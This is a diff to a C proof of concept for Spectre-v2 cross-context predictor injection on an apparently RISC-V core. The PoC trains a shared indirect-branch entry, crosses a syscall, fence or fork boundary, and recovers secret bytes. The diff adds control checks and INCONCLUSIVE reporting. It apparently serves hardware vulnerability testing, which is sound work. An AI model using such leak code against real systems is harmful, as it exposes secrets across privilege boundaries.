@@ -1,10 +1,12 @@
 /**
  * spectre-v2-xctx: cross-context predictor isolation, multi-byte.
  *
- * RAPT_SFENCE_KEEP_STATE resolves to 3 (rapt.svh:96) and no config overrides
+ * RAPT_SFENCE_KEEP_STATE resolves to 3 (rapt.svh) and no config overrides
  * it, so every predictor init/clear port is tied to 1'b0: sfence.vma, fence,
  * U<->S and mret/sret all leave BTB/TAGE/ITT/LP/RAS intact, and no tag carries
- * ASID or privilege.  This PoC trains the shared ITT entry (32 KiB exact alias,
+ * ASID.  On RV64, PcIsolation (rapt_bpu.sv) adds a VA-MSB domain bit separating
+ * the user and kernel halves, but predictor state is still not cleared on a
+ * context switch.  This PoC trains the shared ITT entry (32 KiB exact alias,
  * see spectre-v2.c) then crosses a real context boundary before the victim
  * executes:
  *   arm syscall: U->S/M->U round trip via ecall (getpid);
@@ -170,12 +172,14 @@ static void run_fork(sc_score_t *atk, sc_score_t *nul, uint32_t R,
 #endif
 
 static void report_arm(const char *name, sc_score_t *atk, sc_score_t *nul,
-                       int pos_ok, int expect, uint32_t R, const sc_geom_t *g) {
-  sc_decision_t d = sc_decide(atk, nul, expect, pos_ok);
+                       int pos_ok, int inj_ok, int expect, uint32_t R,
+                       const sc_geom_t *g) {
+  int ctrl_ok = pos_ok && inj_ok;
+  sc_decision_t d = sc_decide(atk, nul, expect, ctrl_ok);
   printf("[%s] attack=%u/%u null=%u/%u argmax=%d nullmax=%d\n",
          name, (unsigned)atk->hits[expect], (unsigned)R,
          (unsigned)nul->hits[expect], (unsigned)R, d.got, d.nullmax);
-  sc_result(name, &d, pos_ok, expect, R, g);
+  sc_result_inj(name, &d, pos_ok, inj_ok, expect, R, g);
 }
 
 int main(void) {
@@ -205,10 +209,16 @@ int main(void) {
     sc_fence();
     gadget_secret();
     sc_fence();
-    sc_probe_array_l1(probe_array, &g, &pos, 0x9999 + r);
+    sc_probe_array_pos_l1(probe_array, &g, &pos, 0x9999 + r, expect);
     pos.rounds++;
   }
-  int pos_ok = pos.hits[expect] >= R / 2;
+  int pos_ok = sc_pos_ok(&pos, expect, R);
+  /* Injection control: same-site indirect misprediction certifies the
+   * redirect+window machinery; the context boundary must not break it. */
+  int inj_ok = sc_inject_pos_l1(al.a, gadget_secret, benign, probe_array, &g,
+                                expect, R);
+  int ctrl_ok = pos_ok && inj_ok;
+  printf("[xctx] controls probe=%d inject=%d\n", pos_ok, inj_ok);
 
   /* Multi-byte leak across the syscall boundary. */
   uint8_t recovered[SECURITY_SECRET_LEN];
@@ -225,10 +235,10 @@ int main(void) {
            i, (uint8_t)secret_str[i], got, (unsigned)scores[i],
            (unsigned)R, ok ? "OK" : "miss");
   }
-  int multibit_ok = pos_ok && matched >= (SECURITY_SECRET_LEN + 1) / 2;
-  printf("SCRESULT spectre-v2-xctx-multibit %s pos=%d leaked=%d/%d rounds=%u\n",
-         multibit_ok ? "VULNERABLE" : "NOT_VULNERABLE", pos_ok, matched,
-         SECURITY_SECRET_LEN, (unsigned)R);
+  int multibit_ok = ctrl_ok && matched >= (SECURITY_SECRET_LEN + 1) / 2;
+  printf("SCRESULT spectre-v2-xctx-multibit %s pos=%d inj=%d leaked=%d/%d rounds=%u\n",
+         !ctrl_ok ? "INCONCLUSIVE" : (multibit_ok ? "VULNERABLE" : "NOT_VULNERABLE"),
+         pos_ok, inj_ok, matched, SECURITY_SECRET_LEN, (unsigned)R);
   printf("[xctx] recovered %d/%d bytes: ", matched, SECURITY_SECRET_LEN);
   for (int i = 0; i < SECURITY_SECRET_LEN; i++)
     putchar((recovered[i] > 31 && recovered[i] < 127) ? recovered[i] : '?');
@@ -240,19 +250,20 @@ int main(void) {
   sc_score_reset(&a0); sc_score_reset(&n0);
   sc_score_reset(&a1); sc_score_reset(&n1);
   run_rounds(0, &a0, &n0, R, &g);
-  report_arm("spectre-v2-xctx-syscall", &a0, &n0, pos_ok, expect, R, &g);
+  report_arm("spectre-v2-xctx-syscall", &a0, &n0, pos_ok, inj_ok, expect, R, &g);
   run_rounds(1, &a1, &n1, R, &g);
-  report_arm("spectre-v2-xctx-fence", &a1, &n1, pos_ok, expect, R, &g);
+  report_arm("spectre-v2-xctx-fence", &a1, &n1, pos_ok, inj_ok, expect, R, &g);
 #if defined(__linux__)
   sc_score_t a2, n2;
   sc_score_reset(&a2); sc_score_reset(&n2);
   run_fork(&a2, &n2, R, &g);
-  report_arm("spectre-v2-xctx-fork", &a2, &n2, pos_ok, expect, R, &g);
+  report_arm("spectre-v2-xctx-fork", &a2, &n2, pos_ok, inj_ok, expect, R, &g);
 #else
   printf("SCRESULT spectre-v2-xctx-fork SKIP reason=linux-only\n");
 #endif
-  if (!pos_ok)
-    printf("[xctx] INCONCLUSIVE: positive control failed\n");
+  if (!ctrl_ok)
+    printf("[xctx] INCONCLUSIVE: probe=%d inject=%d control failed\n",
+           pos_ok, inj_ok);
   sc_alias_free(&al);
   return 0;
 }
